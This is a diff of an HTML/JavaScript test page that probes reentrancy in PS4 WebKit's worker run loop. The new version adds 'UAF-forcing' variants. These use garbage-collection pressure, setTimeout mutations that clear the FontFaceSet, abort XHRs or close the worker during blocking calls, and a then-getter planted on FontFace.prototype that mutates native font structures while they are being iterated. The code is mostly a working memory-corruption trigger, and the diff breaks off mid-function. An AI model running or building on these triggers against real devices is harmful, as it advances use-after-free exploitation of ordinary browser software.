@@ -2,437 +2,519 @@
 <html lang="pt-BR">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
-<title>PS4 WebKit Worker RunLoop Reentrancy Test</title>
-<style>
-  :root { color-scheme: dark; }
-  body { margin: 0; padding: 20px; background: #10151c; color: #e8edf4; font: 15px/1.5 Arial, sans-serif; }
-  main { max-width: 900px; margin: auto; }
-  h1 { font-size: 22px; margin: 0 0 8px; }
-  h2 { font-size: 16px; margin: 22px 0 8px; }
-  p, .note { color: #b8c3d1; }
-  .panel { background: #192330; border: 1px solid #344457; border-radius: 8px; padding: 14px; margin: 12px 0; }
-  label { display: block; margin: 10px 0 5px; color: #dce5ef; }
-  input { box-sizing: border-box; width: 100%; padding: 10px; border: 1px solid #52647a; border-radius: 5px; background: #0e1722; color: #fff; font-size: 14px; }
-  input[type=number] { width: 110px; }
-  .buttons { display: flex; flex-wrap: wrap; gap: 8px; margin-top: 14px; }
-  button { padding: 10px 13px; border: 1px solid #607b9b; border-radius: 5px; background: #254261; color: white; font-weight: 600; cursor: pointer; }
-  button:disabled { opacity: .45; cursor: default; }
-  button.secondary { background: #303b49; }
-  #status { font-weight: bold; color: #c7e6ff; }
-  #log { min-height: 180px; max-height: 430px; overflow: auto; white-space: pre-wrap; overflow-wrap: anywhere; background: #080d13; border: 1px solid #344457; border-radius: 6px; padding: 12px; font: 12px/1.5 Consolas, monospace; }
-  .warning { color: #ffd28b; }
-  .small { font-size: 12px; }
-</style>
+<title>Worker RunLoop Reentrancy Test — UAF-forcing variants</title>
 </head>
 <body>
-<main>
-  <h1>Worker RunLoop Reentrancy — PS4 WebKit</h1>
-  <p>Quatro caminhos relacionados ao commit <code>416954c</code>. Sem WebAssembly. Cada variação roda isoladamente em um Dedicated Worker.</p>
+<p>WorkerDedicatedRunLoop::runInMode — reentrancy probes (UAF-forcing)</p>
+<p>Target commit: 416954cc18ff0269c4783a7d76b3d18ecfec2517</p>
+<p>Tests run independently in Dedicated Workers. WebAssembly is not used.</p>
 
-  <div class="panel">
-    <label for="slowUrl">URL do arquivo grande slow.js (mesma origem do HTML, recomendado)</label>
-    <input id="slowUrl" type="text" autocomplete="off">
+<p>
+  slow.js URL:
+  <input id="slowURL" type="text" size="75">
+</p>
+<p>
+  Ahem.woff URL:
+  <input id="fontURL" type="text" size="75">
+</p>
+<p>
+  Rounds (1–8):
+  <input id="rounds" type="number" min="1" max="8" value="2">
+</p>
+<p>
+  <label><input id="optTimer" type="checkbox" checked> Schedule setTimeout(0) mutation before each blocking call</label><br>
+  <label><input id="optThen" type="checkbox" checked> Install then-getter on FontFace.prototype for font variants</label><br>
+  <label><input id="optClose" type="checkbox"> Aggressive: call self.close() from reentrant callback</label>
+</p>
 
-    <label for="fontUrl">URL usada pelo teste FontFace (pode ser slow.js para teste exploratório)</label>
-    <input id="fontUrl" type="text" autocomplete="off">
+<p>
+  <button id="runAll">Run all variations</button>
+  <button id="runXHR">1. Synchronous XHR</button>
+  <button id="runImport">2. importScripts()</button>
+  <button id="runHelvetica">3a. FontFace local Helvetica</button>
+  <button id="runMissing">3b. FontFace local nonexistent</button>
+  <button id="runAhem">3c. FontFace resources/Ahem.woff</button>
+  <button id="runFontData">3d. FontFace data: URL (sync error path)</button>
+  <button id="runFontThen">3e. FontFace + then-getter (aggressive)</button>
+  <button id="runModule">4. Module loading</button>
+  <button id="clear">Clear log</button>
+</p>
 
-    <label for="rounds">Rodadas por variação (1–4)</label>
-    <input id="rounds" type="number" min="1" max="4" value="1">
-
-    <div class="buttons">
-      <button id="runAll">EXECUTAR AS 4 VARIAÇÕES</button>
-      <button id="runXHR" class="secondary">1. SÍNCRONO XHR</button>
-      <button id="runImport" class="secondary">2. importScripts()</button>
-      <button id="runFont" class="secondary">3. FontFace.load()</button>
-      <button id="runModule" class="secondary">4. MODULE IMPORT</button>
-      <button id="clear" class="secondary">LIMPAR LOG</button>
-    </div>
-  </div>
-
-  <div class="panel">
-    <div>Estado: <span id="status">Aguardando início</span></div>
-    <p class="note small">
-      O detector observa callbacks de FinalizationRegistry durante a operação suspensa. Um callback observado em XHR, importScripts ou FontFace é um indício de execução reentrante, não prova isolada de UAF. Ausência de callback é inconclusiva, pois a coleta e a finalização são não determinísticas.
-    </p>
-    <p class="note small warning">
-      O slow.js não é uma fonte válida. O teste FontFace tenta baixar o recurso e provavelmente falhará na decodificação; para uma verificação conclusiva dessa variação, use uma URL de fonte WOFF/WOFF2/TTF válida. O teste registra tempo e erro para deixar essa limitação visível.
-    </p>
-    <p class="note small">
-      A quarta variação é um teste de controle: o commit informa que o pump de carregamento de módulos permite tarefas do event loop. Portanto, callback durante module import não deve ser classificado automaticamente como a mesma violação encontrada nos pumps privados de XHR/importScripts/font loading.
-    </p>
-  </div>
-
-  <h2>Log</h2>
-  <div id="log"></div>
-</main>
+<pre id="log"></pre>
 
 <script>
 (function () {
-  "use strict";
+    "use strict";
 
-  var slowInput = document.getElementById("slowUrl");
-  var fontInput = document.getElementById("fontUrl");
-  var roundsInput = document.getElementById("rounds");
-  var logBox = document.getElementById("log");
-  var statusBox = document.getElementById("status");
-  var buttons = Array.prototype.slice.call(document.querySelectorAll("button"));
-  var running = false;
+    var logElement = document.getElementById("log");
+    var slowInput = document.getElementById("slowURL");
+    var fontInput = document.getElementById("fontURL");
+    var roundsInput = document.getElementById("rounds");
+    var optTimer = document.getElementById("optTimer");
+    var optThen = document.getElementById("optThen");
+    var optClose = document.getElementById("optClose");
+    var buttons = Array.prototype.slice.call(document.getElementsByTagName("button"));
+    var running = false;
 
-  var defaultSlow = new URL("slow.js", window.location.href).href;
-  slowInput.value = defaultSlow;
-  fontInput.value = defaultSlow;
+    var defaultSlowURL = new URL("slow.js", window.location.href).href;
+    var defaultFontURL = new URL("resources/Ahem.woff", window.location.href).href;
+    slowInput.value = defaultSlowURL;
+    fontInput.value = defaultFontURL;
 
-  function log(message) {
-    var stamp = new Date().toLocaleTimeString();
-    logBox.textContent += "[" + stamp + "] " + message + "\n";
-    logBox.scrollTop = logBox.scrollHeight;
-  }
+    function log(message) {
+        logElement.textContent += message + "\n";
+    }
 
-  function setBusy(value, label) {
-    running = value;
-    buttons.forEach(function (button) {
-      if (button.id !== "clear") button.disabled = value;
-    });
-    statusBox.textContent = label;
-  }
+    function setRunning(value) {
+        var i;
+        running = value;
+        for (i = 0; i < buttons.length; ++i) {
+            if (buttons[i].id !== "clear")
+                buttons[i].disabled = value;
+        }
+    }
 
-  function cacheBusted(url, round) {
-    var separator = url.indexOf("?") === -1 ? "?" : "&";
-    return url + separator + "_wkprobe=" + Date.now() + "_" + round + "_" + Math.floor(Math.random() * 1000000);
-  }
+    function getRounds() {
+        var value = parseInt(roundsInput.value, 10);
+        if (!isFinite(value) || value < 1) value = 1;
+        if (value > 8) value = 8;
+        return value;
+    }
 
-  function workerCommonSource() {
-    return String.raw`
+    function workerBody() {
+        return String.raw`
 "use strict";
 
-var inOperation = false;
+var phase = "before";
+var config = {};
+var aggressiveClose = false;
+var scheduleTimer = true;
+
 var registry = null;
-var callbacksTotal = 0;
-var callbacksDuring = 0;
-var callbacksAfter = 0;
-var microtasksDuring = 0;
-var microtasksTotal = 0;
 var finalizationSupported = typeof FinalizationRegistry === "function";
+var fontFaceSupported = typeof FontFace === "function";
+var xhrSupported = typeof XMLHttpRequest === "function";
+var importScriptsSupported = typeof importScripts === "function";
+var fontsSet = (typeof self !== "undefined" && self.fonts && typeof self.fonts.add === "function") ? self.fonts : null;
+var fontsSetSupported = !!fontsSet;
+
+var callbacksTotal = 0, callbacksBefore = 0, callbacksDuring = 0, callbacksAfter = 0;
+var microtasksTotal = 0, microtasksBefore = 0, microtasksDuring = 0, microtasksAfter = 0;
+var timerFiredTotal = 0, timerFiredDuring = 0, timerFiredAfter = 0;
+var eventsTotal = 0, eventsDuring = 0, eventsAfter = 0;
+var thenGetterHits = 0, thenGetterDuring = 0, thenGetterAfter = 0;
+
+var activeXHR = null;
+var activeFace = null;
+var thenGetterInstalled = false;
 
 if (finalizationSupported) {
-  registry = new FinalizationRegistry(function () {
-    callbacksTotal++;
-    if (inOperation)
-      callbacksDuring++;
-    else
-      callbacksAfter++;
-  });
+    registry = new FinalizationRegistry(function () {
+        callbacksTotal++;
+        if (phase === "before") callbacksBefore++;
+        else if (phase === "during") callbacksDuring++;
+        else callbacksAfter++;
+    });
 }
 
 function dropTargets(count) {
-  if (!registry)
-    return;
-  for (var i = 0; i < count; ++i) {
-    (function (value) {
-      var target = { index: value, padding: [value, value, value, value, value, value, value, value] };
-      registry.register(target, value);
-    })(i);
-  }
+    if (!registry) return;
+    for (var i = 0; i < count; ++i) {
+        (function (value) {
+            var target = { i: value, pad: [value, value, value, value, value, value, value, value] };
+            registry.register(target, value);
+        })(i);
+    }
 }
 
 function churnHeap(iterations) {
-  var sink = null;
-  for (var i = 0; i < iterations; ++i)
-    sink = { index: i, array: [i, i + 1, i + 2], text: "temporary-garbage" };
-  sink = null;
+    var sink = null;
+    for (var i = 0; i < iterations; ++i)
+        sink = { i: i, a: [i, i + 1, i + 2], s: "temporary-garbage" };
+    sink = null;
 }
 
-// GC-pressure helper matching the recursive allocation pattern used in the PS4 tests.
 function ps4GCPressure() {
-  function gcRec(n) {
-    if (n < 1)
-      return {};
-    var temp = { i: "ab" + i + (i / 100000) };
-    temp += "foo";
-    gcRec(n - 1);
-  }
-  for (var i = 0; i < 10000; ++i)
-    gcRec(10);
+    function gcRec(n) {
+        if (n < 1) return {};
+        var temp = { i: "ab" + i + (i / 100000) };
+        temp += "foo";
+        gcRec(n - 1);
+    }
+    for (var i = 0; i < 10000; ++i) gcRec(10);
+}
+
+function allocateBurst() {
+    var arr = new Array(120000);
+    for (var i = 0; i < arr.length; ++i)
+        arr[i] = { i: i, s: "burst-" + i, a: [i, i + 1] };
+    arr = null;
 }
 
 function prepareForOperation() {
-  dropTargets(64);
-  churnHeap(200000);
-  ps4GCPressure();
+    dropTargets(256);
+    churnHeap(200000);
+    ps4GCPressure();
+    allocateBurst();
+    churnHeap(100000);
 }
 
 function cacheBusted(url, round) {
-  var separator = url.indexOf("?") === -1 ? "?" : "&";
-  return url + separator + "_wkprobe=" + Date.now() + "_" + round;
+    var separator = url.indexOf("?") === -1 ? "?" : "&";
+    return url + separator + "_wkprobe=" + new Date().getTime() + "_" + round + "_" + Math.floor(Math.random() * 1000000);
 }
 
-function reportError(error) {
-  return error && error.message ? error.message : String(error);
+function errorText(error) {
+    return error && error.message ? error.message : String(error);
 }
 
-function sendResult(action, rounds, results) {
-  postMessage({
-    type: "done",
-    action: action,
-    rounds: rounds,
-    results: results,
-    finalizationSupported: finalizationSupported,
-    callbacksTotal: callbacksTotal,
-    callbacksDuring: callbacksDuring,
-    callbacksAfter: callbacksAfter,
-    microtasksTotal: microtasksTotal,
-    microtasksDuring: microtasksDuring
-  });
-}
-
-async function runProbe(config) {
-  var action = config.action;
-  var rounds = Math.max(1, Math.min(4, Number(config.rounds) || 1));
-  var slowURL = config.slowURL;
-  var fontURL = config.fontURL || slowURL;
-  var results = [];
-
-  for (var round = 0; round < rounds; ++round) {
-    prepareForOperation();
-    var targetURL = (action === "font") ? fontURL : slowURL;
-    var requestURL = cacheBusted(targetURL, round);
-    var started = Date.now();
-    var outcome = "completed";
-    // For the two synchronous APIs, queue a Promise reaction before entering
-    // the native call. If the nested platform pump drains microtasks, it runs
-    // while inOperation is still true.
-    if ((action === "xhr" || action === "importScripts") && typeof Promise === "function") {
-      Promise.resolve().then(function () {
+function queueMicrotaskProbe() {
+    if (typeof Promise !== "function") return;
+    Promise.resolve().then(function () {
         microtasksTotal++;
-        if (inOperation)
-          microtasksDuring++;
-      });
-    }
-    var errorText = "";
-
-    inOperation = true;
-    try {
-      if (action === "xhr") {
-        if (typeof XMLHttpRequest !== "function")
-          throw new Error("XMLHttpRequest unavailable in this Worker");
-        var xhr = new XMLHttpRequest();
-        xhr.open("GET", requestURL, false);
-        xhr.send(null);
-        if (xhr.status !== 200)
-          throw new Error("Synchronous XHR status=" + xhr.status);
-        outcome = "HTTP " + xhr.status;
-        xhr = null;
-      } else if (action === "importScripts") {
-        if (typeof importScripts !== "function")
-          throw new Error("importScripts unavailable (is this a classic Worker?)");
-        importScripts(requestURL);
-        outcome = "importScripts returned";
-      } else if (action === "font") {
-        if (typeof FontFace !== "function")
-          throw new Error("FontFace unavailable in Worker");
-        var face = new FontFace("WKProbeFont" + round, 'url("' + requestURL + '")');
-        if (self.fonts && typeof self.fonts.add === "function")
-          self.fonts.add(face);
-        try {
-          await face.load();
-          outcome = "FontFace.load resolved; status=" + face.status;
-        } catch (fontError) {
-          outcome = "FontFace.load rejected; status=" + face.status;
-          errorText = reportError(fontError);
-        }
-        face = null;
-      } else if (action === "module") {
-        if (typeof moduleImport !== "function")
-          throw new Error("module import helper unavailable");
-        await moduleImport(requestURL);
-        outcome = "dynamic module import resolved";
-      } else {
-        throw new Error("Unknown action: " + action);
-      }
-    } catch (error) {
-      outcome = "operation error";
-      errorText = reportError(error);
-    } finally {
-      inOperation = false;
-    }
-
-    results.push({
-      round: round + 1,
-      durationMs: Date.now() - started,
-      outcome: outcome,
-      error: errorText
+        if (phase === "before") microtasksBefore++;
+        else if (phase === "during") microtasksDuring++;
+        else microtasksAfter++;
     });
-  }
+}
 
-  // Give already-scheduled finalization work a chance to run after the protected interval.
-  setTimeout(function () {
-    sendResult(action, rounds, results);
-  }, 700);
+// Runs a mutation from the worker event loop. If the engine pumps its run loop
+// during a blocking native call (the condition the commit gates), this fires
+// while phase === "during".
+function scheduleReentrantMutation() {
+    if (!scheduleTimer || typeof setTimeout !== "function") return;
+    setTimeout(function () {
+        timerFiredTotal++;
+        if (phase === "during") timerFiredDuring++; else timerFiredAfter++;
+        try { if (fontsSet && typeof fontsSet.clear === "function") fontsSet.clear(); } catch (e) {}
+        try { if (activeXHR && typeof activeXHR.abort === "function") activeXHR.abort(); } catch (e) {}
+        try { if (activeFace && fontsSet && typeof fontsSet.delete === "function") fontsSet.delete(activeFace); } catch (e) {}
+        if (aggressiveClose && typeof self.close === "function") { try { self.close(); } catch (e) {} }
+    }, 0);
+}
+
+function onFontEvent() {
+    eventsTotal++;
+    if (phase === "during") eventsDuring++; else eventsAfter++;
+    try { if (activeFace && fontsSet && typeof fontsSet.delete === "function") fontsSet.delete(activeFace); } catch (e) {}
+    try { if (fontsSet && typeof fontsSet.clear === "function") fontsSet.clear(); } catch (e) {}
+}
+
+if (fontsSet && typeof fontsSet.addEventListener === "function") {
+    fontsSet.addEventListener("loading", onFontEvent);
+    fontsSet.addEventListener("loadingdone", onFontEvent);
+    fontsSet.addEventListener("loadingerror", onFontEvent);
+}
+
+// Installing a then-getter makes FontFace a thenable. When the engine resolves
+// FontFace.loaded with the face, the promise resolution procedure reads
+// face.then SYNCHRONOUSLY inside the native client notification (CSSFontFace::setStatus).
+// The getter mutates the FontFaceSet while native code still iterates over it.
+function installThenGetter() {
+    if (thenGetterInstalled || !fontFaceSupported) return;
+    var desc = Object.getOwnPropertyDescriptor(FontFace.prototype, "then");
+    var originalGet = desc && desc.get;
+    var originalValue = (desc && typeof desc.value === "function") ? desc.value : null;
+    Object.defineProperty(FontFace.prototype, "then", {
+        configurable: true,
+        enumerable: false,
+        get: function () {
+            thenGetterHits++;
+            if (phase === "during") thenGetterDuring++; else thenGetterAfter++;
+            try { if (fontsSet && typeof fontsSet.delete === "function") fontsSet.delete(this); } catch (e) {}
+            try { if (fontsSet && typeof fontsSet.clear === "function") fontsSet.clear(); } catch (e) {}
+            if (originalGet) return originalGet.call(this);
+            if (originalValue) return originalValue.call(this);
+            return undefined;
+        }
+    });
+    thenGetterInstalled = true;
+}
+
+function sendDone(results) {
+    setTimeout(function () {
+        postMessage({
+            type: "done",
+            action: config.action,
+            fontSource: config.fontSource || "",
+            results: results,
+            finalizationSupported: finalizationSupported,
+            fontFaceSupported: fontFaceSupported,
+            xhrSupported: xhrSupported,
+            importScriptsSupported: importScriptsSupported,
+            fontsSetSupported: fontsSetSupported,
+            thenGetterInstalled: thenGetterInstalled,
+            callbacksTotal: callbacksTotal,
+            callbacksBefore: callbacksBefore,
+            callbacksDuring: callbacksDuring,
+            callbacksAfter: callbacksAfter,
+            microtasksTotal: microtasksTotal,
+            microtasksBefore: microtasksBefore,
+            microtasksDuring: microtasksDuring,
+            microtasksAfter: microtasksAfter,
+            timerFiredTotal: timerFiredTotal,
+            timerFiredDuring: timerFiredDuring,
+            timerFiredAfter: timerFiredAfter,
+            eventsTotal: eventsTotal,
+            eventsDuring: eventsDuring,
+            eventsAfter: eventsAfter,
+            thenGetterHits: thenGetterHits,
+            thenGetterDuring: thenGetterDuring,
+            thenGetterAfter: thenGetterAfter
+        });
+    }, 1000);
+}
+
+function runProbe(cfg) {
+    config = cfg || {};
+    aggressiveClose = !!config.aggressiveClose;
+    scheduleTimer = config.scheduleTimer !== false;
+    if (config.thenGetter) installThenGetter();
+
+    var rounds = Math.max(1, Math.min(8, Number(config.rounds) || 1));
+    var results = [];
+    var round = 0;
+
+    function nextRound() {
+        if (round >= rounds) {
+            sendDone(results);
+            return;
+        }
+
+        phase = "before";
+        prepareForOperation();
+        var currentRound = round++;
+        var started = new Date().getTime();
+        var url = cacheBusted(config.slowURL, currentRound);
+        var outcome = "completed";
+        var detail = "";
+
+        if (config.action === "xhr") {
+            if (!xhrSupported) {
+                results.push({ round: currentRound + 1, durationMs: 0, outcome: "XMLHttpRequest unavailable", detail: "" });
+                setTimeout(nextRound, 0);
+                return;
+            }
+            phase = "during";
+            queueMicrotaskProbe();
+            scheduleReentrantMutation();
+            try {
+                var xhr = new XMLHttpRequest();
+                activeXHR = xhr;
+                xhr.open("GET", url, false);
+                xhr.send(null);
+                var body = xhr.responseText;
+                var bodyLength = body ? body.length : 0;
+                var checksum = 0;
+                if (bodyLength > 0) {
+                    var step = Math.max(1, Math.floor(bodyLength / 4096));
+                    for (var bi = 0; bi < bodyLength; bi += step)
+                        checksum = (checksum + body.charCodeAt(bi)) | 0;
+                }
+                outcome = "Synchronous XHR returned; HTTP status=" + xhr.status
+                    + "; responseChars=" + bodyLength
+                    + "; checksum=" + checksum;
+                if (xhr.status !== 200) detail = "Unexpected HTTP status";
+                body = null;
+                activeXHR = null;
+                xhr = null;
+            } catch (error) {
+                outcome = "Synchronous XHR threw";
+                detail = errorText(error);
+                activeXHR = null;
+            } finally {
+                phase = "after";
+            }
+            results.push({ round: currentRound + 1, durationMs: new Date().getTime() - started, outcome: outcome, detail: detail });
+            setTimeout(nextRound, 0);
+            return;
+        }
+
+        if (config.action === "importScripts") {
+            if (!importScriptsSupported) {
+                results.push({ round: currentRound + 1, durationMs: 0, outcome: "importScripts unavailable", detail: "" });
+                setTimeout(nextRound, 0);
+                return;
+            }
+            phase = "during";
+            queueMicrotaskProbe();
+            scheduleReentrantMutation();
+            try {
+                importScripts(url);
+                outcome = "importScripts returned";
+            } catch (error) {
+                outcome = "importScripts threw";
+                detail = errorText(error);
+            } finally {
+                phase = "after";
+            }
+            results.push({ round: currentRound + 1, durationMs: new Date().getTime() - started, outcome: outcome, detail: detail });
+            setTimeout(nextRound, 0);
+            return;
+        }
+
+        if (config.action === "font") {
+            if (!fontFaceSupported) {
+                results.push({ round: currentRound + 1, durationMs: 0, outcome: "FontFace unavailable", detail: "" });
+                setTimeout(nextRound, 0);
+                return;
+            }
+            var source = config.fontSource;
+            if (source === "ahem")
+                source = 'url("' + cacheBusted(config.fontURL, currentRound) + '")';
+
+            phase = "during";
+            queueMicrotaskProbe();
+            scheduleReentrantMutation();
+            var fontPromise = null;
+            var face = null;
+            try {
+                face = new FontFace("WKRunLoopProbe" + currentRound, source);
+                activeFace = face;
+                if (typeof face.addEventListener === "function") {
+                    face.addEventListener("load", onFontEvent);
+                    face.addEventListener("error", onFontEvent);
+                }
+                if (fontsSet) fontsSet.add(face);
+                fontPromise = face.load();
+                outcome = "FontFace.load() returned a Promise; status-after-call=" + face.status;
+                if (face.status === "loaded" || face.status === "error")
+                    outcome += " [SYNCHRONOUS SETTLEMENT - suspicious]";
+            } catch (error) {
+                outcome = "FontFace construction/load threw";
+                detail = errorText(error);
+            } finally {
+                phase = "after";
+            }
+
+            if (!fontPromise) {
+                results.push({ round: currentRound + 1, durationMs: new Date().getTime() - started, outcome: outcome, detail: detail });
+                setTimeout(nextRound, 0);
+                return;
+            }
+
+            (function (roundNumber, roundStarted, currentFace, initialOutcome) {
+                Promise.resolve(fontPromise).then(function () {
+                    results.push({
+                        round: roundNumber,
+                        durationMs: new Date().getTime() - roundStarted,
+                        outcome: initialOutcome + "; load resolved; final status=" + currentFace.status,
+                        detail: ""
+                    });
+                    setTimeout(nextRound, 0);
+                }, function (error) {
+                    results.push({
+                        round: roundNumber,
+                        durationMs: new Date().getTime() - roundStarted,
+                        outcome: initialOutcome + "; load rejected; final status=" + currentFace.status,
+                        detail: errorText(error)
+                    });
+                    setTimeout(nextRound, 0);
+                });
+            })(currentRound + 1, started, face, outcome);
+            return;
+        }
+
+        if (config.action === "module") {
+            if (typeof moduleImport !== "function") {
+                results.push({ round: currentRound + 1, durationMs: 0, outcome: "dynamic import unavailable", detail: "" });
+                setTimeout(nextRound, 0);
+                return;
+            }
+            phase = "during";
+            queueMicrotaskProbe();
+            scheduleReentrantMutation();
+            var modulePromise = null;
+            try {
+                modulePromise = moduleImport(url);
+                outcome = "dynamic import() started";
+            } catch (error) {
+                outcome = "dynamic import() threw";
+                detail = errorText(error);
+            } finally {
+                phase = "after";
+            }
+
+            if (!modulePromise) {
+                results.push({ round: currentRound + 1, durationMs: 0, outcome: outcome, detail: detail });
+                setTimeout(nextRound, 0);
+                return;
+            }
+
+            Promise.resolve(modulePromise).then(function () {
+                results.push({ round: currentRound + 1, durationMs: new Date().getTime() - started, outcome: outcome + "; module resolved", detail: "" });
+                setTimeout(nextRound, 0);
+            }, function (error) {
+                results.push({ round: currentRound + 1, durationMs: new Date().getTime() - started, outcome: outcome + "; module rejected", detail: errorText(error) });
+                setTimeout(nextRound, 0);
+            });
+            return;
+        }
+
+        results.push({ round: currentRound + 1, durationMs: 0, outcome: "Unknown action", detail: String(config.action) });
+        setTimeout(nextRound, 0);
+    }
+
+    nextRound();
 }
 
 self.onmessage = function (event) {
-  runProbe(event.data || {}).catch(function (error) {
-    postMessage({ type: "fatal", message: reportError(error) });
-  });
+    try {
+        runProbe(event.data || {});
+    } catch (error) {
+        postMessage({ type: "fatal", message: errorText(error) });
+    }
 };
 `;
-  }
-
-  function makeWorkerSource(isModule) {
-    var helper = isModule
-      ? "const moduleImport = async function (url) { return await import(url); };\n"
-      : "const moduleImport = null;\n";
-    return helper + workerCommonSource();
-  }
-
-  function getRounds() {
-    var value = parseInt(roundsInput.value, 10);
-    if (!isFinite(value)) value = 1;
-    return Math.max(1, Math.min(4, value));
-  }
-
-  function validateURLs() {
-    var slowURL = slowInput.value.trim();
-    var fontURL = fontInput.value.trim() || slowURL;
-    if (!slowURL) throw new Error("Informe a URL do slow.js.");
-    var parsedSlow = new URL(slowURL, window.location.href);
-    var parsedFont = new URL(fontURL, window.location.href);
-    if (parsedSlow.protocol !== "https:" && parsedSlow.protocol !== "http:")
-      throw new Error("A URL de slow.js precisa usar HTTP ou HTTPS.");
-    if (parsedFont.protocol !== "https:" && parsedFont.protocol !== "http:")
-      throw new Error("A URL da fonte precisa usar HTTP ou HTTPS.");
-    return { slowURL: parsedSlow.href, fontURL: parsedFont.href };
-  }
-
-  function runOne(action, isModule) {
-    return new Promise(function (resolve) {
-      var urls;
-      try {
-        urls = validateURLs();
-      } catch (error) {
-        log("CONFIG ERROR: " + error.message);
-        resolve(false);
-        return;
-      }
-
-      var source = makeWorkerSource(!!isModule);
-      var blob = new Blob([source], { type: "application/javascript" });
-      var workerURL = URL.createObjectURL(blob);
-      var worker;
-      var finished = false;
-      var watchdog;
-
-      function finish(success) {
-        if (finished) return;
-        finished = true;
-        clearTimeout(watchdog);
-        try { if (worker) worker.terminate(); } catch (ignore) {}
-        try { URL.revokeObjectURL(workerURL); } catch (ignore2) {}
-        resolve(success);
-      }
-
-      try {
-        worker = isModule
-          ? new Worker(workerURL, { type: "module" })
-          : new Worker(workerURL);
-      } catch (error) {
-        log(action + ": não foi possível criar Worker: " + error.message);
-        finish(false);
-        return;
-      }
-
-      log("START " + action + (isModule ? " [module Worker]" : " [classic Worker]"));
-      worker.onmessage = function (event) {
-        var data = event.data || {};
-        if (data.type === "fatal") {
-          log(action + " FATAL: " + data.message);
-          finish(false);
-          return;
-        }
-        if (data.type !== "done") return;
-
-        if (!data.finalizationSupported)
-          log(action + ": FinalizationRegistry NÃO disponível; execução realizada sem detector de reentrada.");
-
-        data.results.forEach(function (result) {
-          var line = action + " round " + result.round + ": " + result.outcome + ", " + result.durationMs + " ms";
-          if (result.error) line += " | " + result.error;
-          log(line);
-        });
-
-        log(action + ": callbacks total=" + data.callbacksTotal +
-            ", DURANTE operação=" + data.callbacksDuring +
-            ", depois=" + data.callbacksAfter);
-        log(action + ": microtasks total=" + data.microtasksTotal +
-            ", microtasks DURANTE operação síncrona=" + data.microtasksDuring);
-
-        if (action === "module") {
-          log("MODULE CONTROL: o commit descreve o pump de module loading como um modo que permite tarefas do event loop; callback durante esse caminho não é, por si só, falha.");
-        } else if (data.callbacksDuring > 0 || data.microtasksDuring > 0) {
-          log("OBSERVAÇÃO: trabalho JavaScript foi executado enquanto " + action + " estava ativo. Isso é evidência de reentrada; não prova UAF isoladamente.");
-        } else if (data.finalizationSupported) {
-          log("SEM OBSERVAÇÃO: nenhum callback foi visto durante " + action + ". Resultado inconclusivo; GC/finalização são não determinísticos.");
-        }
-        finish(true);
-      };
-
-      worker.onerror = function (event) {
-        log(action + " WORKER ERROR: " + (event.message || "erro sem mensagem"));
-        finish(false);
-      };
-
-      watchdog = setTimeout(function () {
-        log(action + ": timeout de 90 segundos; Worker encerrado.");
-        finish(false);
-      }, 90000);
-
-      worker.postMessage({
-        action: action,
-        rounds: getRounds(),
-        slowURL: urls.slowURL,
-        fontURL: urls.fontURL
-      });
-    });
-  }
-
-  async function runSequence(items) {
-    if (running) return;
-    setBusy(true, "Executando testes...");
-    for (var i = 0; i < items.length; ++i) {
-      await runOne(items[i].action, items[i].module);
     }
-    setBusy(false, "Sequência concluída — verifique os resultados.");
-    log("SEQUÊNCIA CONCLUÍDA");
-  }
 
-  document.getElementById("runXHR").onclick = function () {
-    runSequence([{ action: "xhr", module: false }]);
-  };
-  document.getElementById("runImport").onclick = function () {
-    runSequence([{ action: "importScripts", module: false }]);
-  };
-  document.getElementById("runFont").onclick = function () {
-    runSequence([{ action: "font", module: false }]);
-  };
-  document.getElementById("runModule").onclick = function () {
-    runSequence([{ action: "module", module: true }]);
-  };
-  document.getElementById("runAll").onclick = function () {
-    runSequence([
-      { action: "xhr", module: false },
-      { action: "importScripts", module: false },
-      { action: "font", module: false },
-      { action: "module", module: true }
-    ]);
-  };
-  document.getElementById("clear").onclick = function () {
-    if (!running) logBox.textContent = "";
-  };
+    function makeWorkerSource(isModule) {
+        var prefix;
+        if (isModule)
+            prefix = 'var moduleImport = function (url) { return import(url); };\n';
+        else
+            prefix = 'var moduleImport = null;\n';
+        return prefix + workerBody();
+    }
 
-  log("Ready. slow.js padrão: " + defaultSlow);
-  log("WebAssembly não é utilizado neste teste.");
-})();
-</script>
-</body>
-</html>
+    function validateURLs() {
+        var slowURL = new URL(slowInput.value, window.location.href);
+        var fontURL = new URL(fontInput.value, window.location.href);
+        if (slowURL.protocol !== "https:" && slowURL.protocol !== "http:")
+            throw new Error("slow.js precisa usar HTTP ou HTTPS.");
+        if (fontURL.protocol !== "https:" && fontURL.protocol !== "http:")
+            throw new Error("Ahem.woff precisa usar HTTP ou HTTPS.");
+        if (slowURL.origin !== window.location.origin)
+            throw new Error("Use slow.js na mesma origem do HTML para este teste.");
+        if (fontURL.origin !== window.location.origin)
+            throw new Error("Use Ahem.woff na mesma origem do HTML para este teste.");
+        return { slowURL: slowURL.href, fontURL: fontURL.href };
+    }
+
+    function runOne(item) {
+        var action = item.action;
+        var isModule = !!item.module;
+        var fontSource = item.fontSource || "";
+        return new Promise(function (resolve) {
+            var urls;
+            try {
+                urls = validateURLs();
+            } catch (error) {
+                log("CONFIG ERROR: " + error.message);
+                resolve(false);
+                return;
+            }
+
+            var source = makeWorkerSource(isModule);
+            var workerBlob = new Blob([source], { type: "application/javascript" });
+            var workerURL = URL.createObjectURL(workerBlob);
+            var worker = null;
+            var finished = false;
+            var watchdog = null;
+
+            function finish(result) {
+                if (finished) return;
+                finished = true;
+                if (watchdog) clearTimeout(watchdog);
+                try { if (worker) worker.terminate(); } catch (ignore) { }
+                try
